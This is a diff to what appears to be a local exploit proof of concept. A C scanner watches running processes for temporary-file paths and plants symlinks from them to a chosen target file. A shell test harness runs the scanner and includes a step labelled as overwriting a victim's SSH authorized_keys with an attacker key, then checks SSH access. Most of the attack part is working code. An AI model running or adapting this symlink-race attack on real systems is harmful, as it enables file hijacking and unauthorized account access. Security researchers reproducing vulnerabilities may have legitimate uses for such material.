@@ -67,6 +67,8 @@ int main(int argc, char **argv) {
     fprintf(log, "READY uid=%d target=%s\n", (int)getuid(), target);
     struct timespec start; clock_gettime(CLOCK_MONOTONIC, &start);
     char last_fail[512] = "";
+    char seen[64][256];
+    int seen_count = 0;
     for (;;) {
         struct timespec now; clock_gettime(CLOCK_MONOTONIC, &now);
         double elapsed = (now.tv_sec - start.tv_sec) + (now.tv_nsec - start.tv_nsec) / 1000000000.0;
@@ -91,12 +93,24 @@ int main(int argc, char **argv) {
                 size_t tl = strnlen(tok, (size_t)(n - off));
                 for (int k = 0; k < 2; k++) {
                     size_t kl = strlen(keys[k]);
-                    if (tl > kl && strncmp(tok, keys[k], kl) == 0) {
-                        const char *val = tok + kl;
-                        size_t vl = tl - kl;
+                    const char *found = strstr(tok, keys[k]);
+                    if (found != NULL) {
+                        const char *val = found + kl;
+                        size_t vl = strlen(val);
                         if (vl > 0 && vl < 500 && val[0] == '/') {
                             char path[512];
                             memcpy(path, val, vl); path[vl] = 0;
+                            int known = 0;
+                            for (int si = 0; si < seen_count; si++) {
+                                if (strcmp(seen[si], path) == 0) { known = 1; break; }
+                            }
+                            if (!known && seen_count < 64) {
+                                strncpy(seen[seen_count], path, 255);
+                                seen[seen_count][255] = 0;
+                                seen_count++;
+                                fprintf(log, "SEEN uid=%d kind=%s pid=%s path=%s\n", (int)getuid(), kinds[k], e->d_name, path);
+                                fflush(log);
+                            }
                             if (symlink(target, path) == 0) {
                                 fprintf(log, "PLANTED uid=%d kind=%s pid=%s path=%s target=%s\n",
                                         (int)getuid(), kinds[k], e->d_name, path, target);
@@ -201,7 +215,7 @@ echo "FB_TARGET_CONTENT=$(tr '\n' '|' < "$TARGET")"
 sudo pkill -f "$WORK/scanner" 2>/dev/null || true
 sleep 0.3
 echo "MARKER_SCAN_LOG_BEGIN"
-head -20 /tmp/v5e021-marker-scan.log 2>/dev/null || true
+head -40 /tmp/v5e021-marker-scan.log 2>/dev/null || true
 echo "MARKER_SCAN_LOG_END"
 
 # --- no-attacker control (scanner stopped) ---
@@ -230,7 +244,7 @@ echo "PRIVATE_TMPDIR_TARGET_CONTENT=$(tr '\n' '|' < "$TARGET")"
 sudo pkill -f "$WORK/scanner" 2>/dev/null || true
 sleep 0.3
 echo "PRIVATE_SCAN_LOG_BEGIN"
-head -10 /tmp/v5e021-priv-scan.log 2>/dev/null || true
+head -20 /tmp/v5e021-priv-scan.log 2>/dev/null || true
 echo "PRIVATE_SCAN_LOG_END"
 
 # --- downstream: overwrite victim authorized_keys with attacker key (file-based app path) ---
@@ -294,7 +308,7 @@ sleep 0.3
 echo "AUTH_OVERWRITE_HITS=$AUTH_HITS"
 echo "AUTH_KEYS_HEAD=$(head -1 "$AUTH" | cut -c1-100)"
 echo "AUTH_SCAN_LOG_BEGIN"
-head -10 /tmp/v5e021-auth-scan.log 2>/dev/null || true
+head -20 /tmp/v5e021-auth-scan.log 2>/dev/null || true
 echo "AUTH_SCAN_LOG_END"
 
 AFTER_OUT="$(ssh_try)"; AFTER_RC=$?
